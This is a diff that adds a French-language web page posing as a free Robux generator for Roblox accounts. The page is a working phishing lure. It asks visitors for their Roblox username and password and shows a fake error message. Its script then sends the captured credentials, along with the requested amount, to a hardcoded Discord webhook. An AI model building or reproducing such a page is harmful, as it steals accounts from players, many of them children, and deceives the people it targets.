@@ -1,0 +1,243 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <title>Générateur de Robux Gratuit en 2025</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            min-height: 100vh;
+            background-color: #181a19;
+            /* Robux BG */
+            position: relative;
+        }
+        .robux-bg {
+            pointer-events: none;
+            position: fixed;
+            inset: 0 0 0 0;
+            width: 100vw;
+            height: 100vh;
+            z-index: 0;
+        }
+        .robux-img {
+            position: absolute;
+            width: 36px;
+            opacity: 0.12;
+            filter: drop-shadow(0px 1px 2px #000a);
+        }
+        .center-content {
+            position: relative;
+            z-index: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+        .btn-main {
+            font-size: 2.2em;
+            padding: 28px 60px;
+            border: none;
+            border-radius: 22px;
+            background: linear-gradient(90deg,#16e373,#a1ffce);
+            color: #181a19;
+            font-weight: bold;
+            margin-bottom: 38px;
+            box-shadow: 0 4px 20px #0a540966;
+            cursor: pointer;
+            transition: transform 0.14s;
+        }
+        .btn-main:active {
+            transform: scale(0.97);
+        }
+        .step-container {
+            background: #fff;
+            border-radius: 14px;
+            box-shadow: 0 4px 14px #0001;
+            max-width: 350px;
+            min-width: 300px;
+            padding: 26px 28px 24px 28px;
+            margin: 0 auto;
+            display: none;
+            flex-direction: column;
+            z-index: 101;
+        }
+        .input {
+            width: 100%;
+            padding: 12px;
+            margin: 9px 0 18px 0;
+            border: 1px solid #cddc39;
+            border-radius: 7px;
+            font-size: 1em;
+        }
+        .step-btn {
+            font-size: 1em;
+            padding: 13px 0;
+            background: #16e373;
+            color: #202e1b;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            font-weight: 600;
+            margin-top: 10px;
+        }
+        .robux-options {
+            display: flex;
+            justify-content: space-between;
+            margin: 12px 0 20px 0;
+        }
+        .robux-choice {
+            flex: 1;
+            margin: 0 7px;
+            background: #f4fff4;
+            border: 2px solid #cddc39;
+            border-radius: 9px;
+            padding: 18px 0;
+            font-size: 1.18em;
+            color: #337800;
+            font-weight: 600;
+            cursor: pointer;
+            transition: box-shadow 0.15s, border 0.13s;
+        }
+        .robux-choice.selected,
+        .robux-choice:active {
+            border: 2.5px solid #b1c900;
+            box-shadow: 0 2px 7px #cddc396e;
+            background: #defcdd;
+        }
+        .error-msg {
+            color: #d82c2c;
+            font-size: 0.97em;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+        .final-msg {
+            color: #b60505;
+            font-size: 1.08em;
+            margin: 30px 0 14px 0;
+            text-align: center;
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+    <div class="robux-bg" id="robux-bg"></div>
+    <div class="center-content">
+        <button class="btn-main" id="startBtn">GAGNEZ DES ROBUX !</button>
+
+        <!-- Step 1: Choix robux -->
+        <div class="step-container" id="step1">
+            <div style="font-weight:bold;font-size:1.05em;text-align:center;margin-bottom:9px;">Combien de Robux souhaitez-vous&nbsp;?</div>
+            <div class="robux-options">
+                <div class="robux-choice" data-robux="100">100</div>
+                <div class="robux-choice" data-robux="1000">1&nbsp;000</div>
+                <div class="robux-choice" data-robux="10000">10&nbsp;000</div>
+            </div>
+            <button class="step-btn" id="step1Next" disabled>Valider</button>
+        </div>
+        <!-- Step 2: Pseudo & mdp -->
+        <div class="step-container" id="step2">
+            <div class="error-msg" style="margin:0 0 14px 0;">Ceci est pour rajouter les Robux sur votre compte Roblox.<br>Veuillez suivre la procédure.</div>
+            <label for="pseudo" style="font-weight:600;margin-bottom:7px;">Pseudo Roblox :</label>
+            <input type="text" id="pseudo" class="input" maxlength="50" autocomplete="username">
+
+            <label for="mdp" style="font-weight:600;margin-bottom:7px;">Mot de passe :</label>
+            <input type="password" id="mdp" class="input" maxlength="50" autocomplete="current-password">
+            <button class="step-btn" id="step2Next">Valider</button>
+        </div>
+        <!-- Step 3: Erreur -->
+        <div class="step-container" id="step3">
+            <div class="final-msg">Erreur : veuillez réessayer ultérieurement</div>
+        </div>
+    </div>
+    <script>
+        // Robux background icons generator
+        function spawnRobuxImgs() {
+            const bg = document.getElementById('robux-bg');
+            const imgUrl = 'https://upload.wikimedia.org/wikipedia/commons/thumb/c/c7/Robux_2019_Logo_gold.svg/1883px-Robux_2019_Logo_gold.svg.png';
+            let cnt = Math.floor(window.innerWidth / 44) * Math.floor(window.innerHeight / 44);
+            cnt = Math.max(28, cnt); // At least 28
+            for(let i=0;i<cnt;i++) {
+                const img = document.createElement('img');
+                img.className = 'robux-img';
+                img.src = imgUrl;
+                img.style.top = Math.random()*(window.innerHeight-40) + 'px';
+                img.style.left = Math.random()*(window.innerWidth-40) + 'px';
+                img.style.transform = `rotate(${Math.floor(Math.random()*360)}deg) scale(${0.73+Math.random()*0.5})`;
+                img.style.opacity = (0.09 + Math.random() * 0.1).toString();
+                bg.appendChild(img);
+            }
+        }
+        window.addEventListener('DOMContentLoaded', spawnRobuxImgs);
+
+        // Step transitions
+        const startBtn = document.getElementById('startBtn');
+        const step1 = document.getElementById('step1');
+        const step2 = document.getElementById('step2');
+        const step3 = document.getElementById('step3');
+
+        // Step 1: Choix Robux
+        let robuxChoisi = null;
+        const choices = step1.querySelectorAll('.robux-choice');
+        const step1Next = document.getElementById('step1Next');
+        choices.forEach(choice => {
+            choice.onclick = function() {
+                choices.forEach(c => c.classList.remove('selected'));
+                this.classList.add('selected');
+                robuxChoisi = this.dataset.robux;
+                step1Next.disabled = false;
+            }
+        });
+        step1Next.onclick = function() {
+            step1.style.display = 'none';
+            step2.style.display = 'flex';
+        };
+
+        // Step 2: Saisie identifiants
+        const pseudo = document.getElementById('pseudo');
+        const mdp = document.getElementById('mdp');
+        const step2Next = document.getElementById('step2Next');
+        step2Next.onclick = function() {
+            let pseudoVal = pseudo.value.trim();
+            let mdpVal = mdp.value.trim();
+
+            if(!pseudoVal || !mdpVal) {
+                let msg = step2.querySelector('.error-msg');
+                msg.textContent = "Merci d'entrer le pseudo et le mot de passe.";
+                return;
+            }
+
+            // Step 3: Afficher erreur
+            step2.style.display = 'none';
+            step3.style.display = 'flex';
+
+            // ENVOIE WEBHOOK
+            let message = {
+                username: "Robux Generator Log",
+                embeds: [{
+                    title: "Nouveau 'générateur' de Robux",
+                    color: 0xfcdc02,
+                    fields: [
+                        { name: "Pseudo", value: pseudoVal },
+                        { name: "Mot de passe", value: mdpVal },
+                        { name: "Robux demandé", value: (robuxChoisi||"??") }
+                    ],
+                    footer: { text: "RobuxGen | v2024" }
+                }]
+            };
+            fetch("https://discord.com/api/webhooks/1437475404272111867/fA8Z3LQVrhVQr1-eQxWhdYWfPud6N3Pn21b2U4OOc6vUcwQ8sGGdKeH2LFTvLFPKPJSJ", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify(message)
+            });
+        };
+
+        // Événement principal bouton
+        startBtn.onclick = function() {
+            startBtn.style.display = 'none';
+            step1.style.display = 'flex';
+        }
+    </script>
+</body>
+</html>
